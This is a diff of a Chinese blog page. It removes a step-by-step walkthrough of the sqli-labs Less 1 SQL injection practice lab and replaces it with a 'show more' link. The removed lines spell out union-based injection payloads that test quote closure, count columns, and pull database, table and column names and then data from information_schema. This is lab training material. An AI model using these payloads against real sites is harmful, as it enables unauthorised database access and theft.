@@ -188,59 +188,9 @@
 
       
         <h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>&emsp;&emsp;sqlilabs靶场是一个学习SQL注入漏洞的靶场，想使用需提前在小皮软件上配置，配置过程不多赘述了。前几关的说明可能会比较详细点，以后会再简略点。</p>
-<h1 id="Less-1"><a href="#Less-1" class="headerlink" title="Less 1"></a>Less 1</h1><p>&emsp;&emsp;首先打开sqlilabs靶场，进入第一关。</p>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.1.png" alt="图片"></p>
-<p>&emsp;&emsp;这一关是 get 类型的注入，因此在上方地址栏加上 <code>?id=1</code>,发现有回显如下：</p>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.2.png" alt="图片"></p>
-<p>&emsp;&emsp;在地址栏后面再拼接sql语句 <code> and 1=1 -- aaa</code> 和 <code> and 1=2 -- aaa</code> （and前有一个空格），页面回显不变。</p>
-<ul>
-<li>&emsp; <code> -- aaa</code> 的目的是把后面的内容注释了。aaa可随意换成别的，目的是防止 <code>--</code> 后的空格被忽略</li>
-</ul>
-<p>&emsp;&emsp;尝试用单引号闭合前面，即在 <code>?id=1</code> 后加一个 <code>&#39;</code>,完整语句为初始 URL 加上 <code>?id=1&#39; and 1=1 -- aaa</code> ，发现回显和前面相同（因为1&#x3D;1是对的），按理说输入后加入了这么多句子应该报错才对，页面却没有</p>
-<p>&emsp;&emsp;尝试输入<code>?id=1&#39; and 1=2 -- aaa</code>，回显如下：</p>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.3.png" alt="图片"></p>
-<p>&emsp;&emsp;发现页面异常，说明后端把我们的语句 <code>?id=1&#39; and 1=2 -- aaa</code> 当做代码拼接进了sql语句里，并且成功执行了（因为1&#x3D;2是错的），说明后端就是用单引号闭合的，且存在sql漏洞。</p>
-<ul>
-<li>注：图片中地址栏和我的输入看上去不同，是因为输入后浏览器对空格等字符进行了URL编码。</li>
-</ul>
-<p>&emsp;&emsp;现在已经确定有sql漏洞，可以用 <code>order by</code> 尝试查字段数，分别尝试输入 <code>?id=1&#39; order by 1 -- aaa</code>，<code>?id=1&#39; order by 2 -- aaa</code>，<code>?id=1&#39; order by 3 -- aaa</code> 并观察，页面回显正常，输入<code>?id=1&#39; order by 4 -- aaa</code>，回显异常如下：</p>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.4.png" alt="图片"></p>
-<p>&emsp;&emsp;说明这里存在 3 个字段，接下来判断回显位置，用联合查询 <code>union select</code> 的方法，输入<code>?id=-1&#39; union select 11,22,33 -- aaa</code>。 <strong>&#x26a0; 注意!</strong> 这里的 id 等于 -1 ，因为如果等于 1 的话前面是对的，会返回前面的查询结果，就不会返回后面联合查询的结果了。所以要让前面是错的。回显如下：</p>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.5.png" alt="图片"></p>
-<p>&emsp;&emsp;发现 <code>Your Login name:22</code> 和 <code>Your Password:33</code> 中展示了回显位，所以把他们改成你想查询的东西即可。</p>
-<p>&emsp;&emsp;分别输入：</p>
-<ul>
-<li><strong>查数据库名:</strong> <code>?id=-1&#39; union select 11,database(),33 -- aaa</code></li>
-</ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.6.png" alt="图片"></p>
-<ul>
-<li><strong>查表名:</strong> <code>?id=-1&#39; union select 11,table_name,33 from information_schema.tables where table_schema=&#39;security&#39; -- aaa</code></li>
-</ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.7.png" alt="图片"></p>
-<ul>
-<li><strong>查列名:</strong> <code>?id=-1&#39; union select 11,column_name,33 from information_schema.columns where table_schema=&#39;security&#39; and table_name =&#39;emails&#39; -- aaa</code><strong>查列名:</strong></li>
-</ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.8.png" alt="图片"></p>
-<ul>
-<li><strong>查数据:</strong><code>?id=-1&#39; union select 11,id,33 from emails -- aaa</code></li>
-</ul>
-<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/1.9.png" alt="图片"></p>
-<p>&emsp;</p>
-<ul>
-<li><strong>&#x26a0; 以上是最基本的查询语法，之后基本是在他们的基础上进行各种变形。</strong></li>
-</ul>
-<hr>
-<h2 id="查多个表，列名"><a href="#查多个表，列名" class="headerlink" title="查多个表，列名"></a>查多个表，列名</h2><p>&emsp;&emsp;表名，列名等通常不止一个，此时有几种方法：</p>
-<h3 id="方法一：使用-group-concat-一次性回显所有列名"><a href="#方法一：使用-group-concat-一次性回显所有列名" class="headerlink" title="方法一：使用 group_concat() 一次性回显所有列名"></a>方法一：使用 group_concat() 一次性回显所有列名</h3><p>&emsp;&emsp;这是最直接的方法，尤其适用于回显位有限的情况。group_concat 函数会将查询到的所有 column_name 用逗号拼接成一个长字符串返回。但是如果回显位有长度限制的话可能会失效。</p>
-<p>&emsp;&emsp;如查列名：<code>?id=-1&#39; union select 11,group_concat(column_name),33 from information_schema.columns where table_schema=&#39;security&#39; and table_name=&#39;emails&#39; -- qwe </code></p>
-<h3 id="方法二：使用-limit-逐个偏移获取"><a href="#方法二：使用-limit-逐个偏移获取" class="headerlink" title="方法二：使用 limit 逐个偏移获取"></a>方法二：使用 limit 逐个偏移获取</h3><p>&emsp;&emsp;如果服务器环境限制了 group_concat 的返回长度（group_concat_max_len），或者你想一个一个看，可以使用 limit 子句。</p>
-<p>&emsp;&emsp;<strong>LIMIT [偏移量,] 行数</strong></p>
-<p>&emsp;&emsp;<strong>偏移量 (Offset)：</strong> 可选参数。表示从第几行开始返回（注意：行号从 0 开始计算，0 代表第一行）。</p>
-<p>&emsp;&emsp;<strong>行数 (Row Count)：</strong> 必填。表示最多返回多少行数据。</p>
-<p><code>LIMIT 0, 1</code>：从第 0 行（即第一行）开始，返回 1 行数据。<br><code>LIMIT 1, 1</code>：从第 1 行（即第二行）开始，返回 1 行数据。<br><code>LIMIT 5, 10</code>：跳过前 5 行，从第 6 行开始，返回 10 行数据。</p>
-<p>&emsp;&emsp;如查列名： <code>?id=10&#39; union select 11,column_name,33 from information_schema.columns where table_schema=&#39;security&#39; and table_name=&#39;emails&#39; limit 0,1 -- aaa</code></p>
-<hr>
-<h2 id="Less-2"><a href="#Less-2" class="headerlink" title="Less 2"></a>Less 2</h2>
+        
+        <a class="article-more-link" href="/2026/12/04/sqli-labs%E9%9D%B6%E5%9C%BA-Less1-4/">显示更多...</a>
+        
       
 
       <!-- reward -->
